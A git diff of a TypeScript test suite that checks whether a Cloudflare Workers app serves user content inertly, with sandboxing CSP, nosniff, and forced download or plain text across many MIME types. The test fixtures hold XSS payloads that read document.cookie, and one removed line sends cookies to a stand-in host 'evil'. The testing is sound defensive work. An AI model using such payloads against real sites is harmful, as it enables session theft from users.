@@ -14,7 +14,7 @@
 import { env, SELF } from "cloudflare:test";
 import { describe, it, expect } from "vitest";
 import type { HiveDO } from "../../entities/Hive/hive";
-import { inertHeaders, ACTIVE_SERVED_MIME } from "../../shared/Routing/routes/io";
+import { inertHeaders, UNSANDBOXED_SERVED_MIME } from "../../shared/Routing/routes/io";
 
 // These tests run without MNEMION_SECRET → dev mode, so `visibility: public`
 // content serves unauthenticated and we can drive the real HTTP egress.
@@ -76,35 +76,44 @@ async function publicHtmlPublication(hive: DurableObjectStub<HiveDO>, path: stri
   return `/p/${path}`;
 }
 
+async function publicRssPublication(hive: DurableObjectStub<HiveDO>, path: string): Promise<string> {
+  await publicHtmlPublication(hive, `${path}-seed`);
+  const pub = JSON.parse(await hive.mutate("_publications", "create", JSON.stringify({
+    path, source_pattern: "inert_notes", format: "rss", visibility: "public",
+    template: '<x:script xmlns:x="http://www.w3.org/1999/xhtml">alert(document.cookie)</x:script>{{title}}',
+  })));
+  if (pub.error) throw new Error(`publication create failed: ${pub.message}`);
+  return `/p/${path}`;
+}
+
 const EGRESS_ROUTES: Egress[] = [
   {
     name: "/o/:path (agent egress)",
     setup: (hive) => publicHtmlOutput(hive, "inert-o"),
   },
   {
-    name: "/p/:path (publication, text/html)",
-    setup: (hive) => publicHtmlPublication(hive, "inert-p"),
+    name: "/o/:path (agent egress, application/xml)",
+    setup: async (hive) => {
+      const r = JSON.parse(await hive.mutate("_outputs", "create", JSON.stringify({
+        path: "inert-xml",
+        content: '<html xmlns="http://www.w3.org/1999/xhtml"><script>alert(document.cookie)</script></html>',
+        mime_type: "application/xml",
+        visibility: "public",
+      })));
+      if (r.error) throw new Error(`output create failed: ${r.message}`);
+      return "/o/inert-xml";
+    },
   },
   {
-    name: "/f/:id (document store)",
-    // Drivable only when the DOCUMENTS binding exists (absent by default/CI;
-    // locally simulated R2 in the vitest pool once enabled). Plants an ACTIVE
-    // text/html document through the real two-step upload, then serves it. When
-    // the binding is absent the helper-level assertion below still proves
-    // serveDocument's headers over every active MIME.
+    name: "/p/:path (publication, rss)",
+    setup: (hive) => publicRssPublication(hive, "inert-rss"),
+  },
+  {
+    name: "/page/:path (public page)",
     setup: async (hive) => {
-      if (!(env as any).DOCUMENTS) return null;
-      const doc = JSON.parse(await hive.mutate("_documents", "create", JSON.stringify({
-        title: "inert-f", visibility: "public",
-      })));
-      if (doc.error) throw new Error(`document create failed: ${doc.message}`);
-      const up = await SELF.fetch(`https://test.local/f/${doc.upload_token}`, {
-        method: "POST",
-        headers: { "Content-Type": "text/html" },
-        body: "<script>document.location='//evil/?'+document.cookie</script>",
-      });
-      if (up.status !== 201) throw new Error(`document upload failed: ${up.status}`);
-      return `/f/${doc.entry.id}`;
+      const r = JSON.parse(await hive.mutate("_pages", "create", JSON.stringify({ name: "Inert", path: "inert-page", visibility: "public" })));
+      if (r.error) throw new Error(`page create failed: ${r.message}`);
+      return "/page/inert-page";
     },
   },
 ];
@@ -126,41 +135,47 @@ describe("served-content inertness totality", () => {
     expect(driven).toBeGreaterThanOrEqual(2);
   });
 
-  // The chokepoint itself, exercised over its whole active-type domain. /f's live
-  // hop can't run without R2, so this is the registry-driven oracle that every
-  // active MIME (including what an uploader could pick for a document) is made
-  // inert by the helper serveDocument routes through.
-  it("inertHeaders neutralizes every ACTIVE MIME (egress + file-store policy)", () => {
-    expect(ACTIVE_SERVED_MIME.size).toBeGreaterThan(0);
-    for (const mime of ACTIVE_SERVED_MIME) {
-      // Egress policy: sandboxed render.
-      const egress = inertHeaders(mime);
-      expect(egress.active, `${mime} classified active`).toBe(true);
-      expect(egress.headers["X-Content-Type-Options"]).toBe("nosniff");
-      expect(egress.headers["Content-Security-Policy"], `${mime} sandboxed`).toContain("sandbox");
+  // The chokepoint itself. Sandbox is the default for EVERY type, so this is a
+  // property over all of them, not a list of the ones someone thought of: a
+  // long list of types browsers render as active documents (HTML, SVG and every
+  // XML dialect among them), plus passive and made-up types, all come back
+  // sandboxed — except the one declared exception, PDF.
+  const BROWSER_ACTIVE = [
+    "text/html", "application/xhtml+xml", "image/svg+xml", "text/xml", "application/xml",
+    "application/rss+xml", "application/atom+xml", "application/xslt+xml", "text/xsl",
+    "application/mathml+xml", "application/vnd.foo+xml", "text/javascript", "application/javascript",
+    "application/ecmascript", "multipart/x-mixed-replace", "message/rfc822", "text/vtt",
+  ];
+  const OTHER = ["text/plain", "text/csv", "text/markdown", "application/json; charset=utf-8",
+    "image/png", "image/jpeg", "application/octet-stream", "", "weird/type", "TEXT/HTML; charset=x"];
 
-      // File-store policy (/f): sandboxed AND forced to download.
-      const file = inertHeaders(mime, { forceAttachment: true });
-      expect(file.headers["Content-Security-Policy"]).toContain("sandbox");
-      expect(file.headers["Content-Disposition"], `${mime} attachment`).toBe("attachment");
-      expect(file.headers["X-Content-Type-Options"]).toBe("nosniff");
+  it("inertHeaders sandboxes every type but the declared exception (egress + file-store policy)", () => {
+    expect([...UNSANDBOXED_SERVED_MIME]).toEqual(["application/pdf"]);
+    for (const mime of [...BROWSER_ACTIVE, ...OTHER]) {
+      for (const opts of [{}, { forceAttachment: true }, { csp: "style-src 'unsafe-inline'" }]) {
+        const h = inertHeaders(mime, opts);
+        expect(h.headers["X-Content-Type-Options"], `${mime} nosniff`).toBe("nosniff");
+        expect(h.headers["Content-Security-Policy"], `${mime} sandboxed`).toMatch(/^sandbox; default-src 'none'/);
+      }
     }
+    // From the file store, a browser-active type either downloads or is served
+    // as plain text (an unknown type), never rendered inline as itself.
+    for (const mime of BROWSER_ACTIVE) {
+      const h = inertHeaders(mime, { forceAttachment: true });
+      expect(h.headers["Content-Disposition"] === "attachment" || h.contentType.startsWith("text/plain"), `${mime} not rendered`).toBe(true);
+    }
+    // PDF: rendered by the browser's isolated viewer, inline, no sandbox.
+    const pdf = inertHeaders("application/pdf", { forceAttachment: true });
+    expect(pdf.headers["Content-Security-Policy"]).toBeUndefined();
+    expect(pdf.headers["Content-Disposition"]).toBeUndefined();
   });
 
-  it("inertHeaders keeps SAFE types inline + nosniff, and forces unknown → text/plain", () => {
-    // Safe types serve as-is (no sandbox/attachment), but still nosniff.
-    for (const safe of ["text/plain", "application/pdf", "image/png", "application/json; charset=utf-8"]) {
-      const h = inertHeaders(safe);
-      expect(h.active, `${safe} not active`).toBe(false);
-      expect(h.contentType, `${safe} preserved`).toBe(safe);
-      expect(h.headers["X-Content-Type-Options"]).toBe("nosniff");
-      expect(h.headers["Content-Security-Policy"]).toBeUndefined();
+  it("inertHeaders passes known types through and serves unknown ones as text/plain", () => {
+    for (const known of ["text/plain", "application/pdf", "image/png", "application/json; charset=utf-8", "application/rss+xml"]) {
+      expect(inertHeaders(known).contentType, `${known} preserved`).toBe(known);
     }
-    // Unknown / missing → inert plain text.
-    for (const unk of ["application/octet-stream", "", null, undefined, "weird/type"]) {
-      const h = inertHeaders(unk as any);
-      expect(h.contentType, `${String(unk)} → text/plain`).toBe("text/plain; charset=utf-8");
-      expect(h.headers["X-Content-Type-Options"]).toBe("nosniff");
+    for (const unk of ["application/octet-stream", "", null, undefined, "weird/type", "text/javascript"]) {
+      expect(inertHeaders(unk as any).contentType, `${String(unk)} → text/plain`).toBe("text/plain; charset=utf-8");
     }
   });
 });
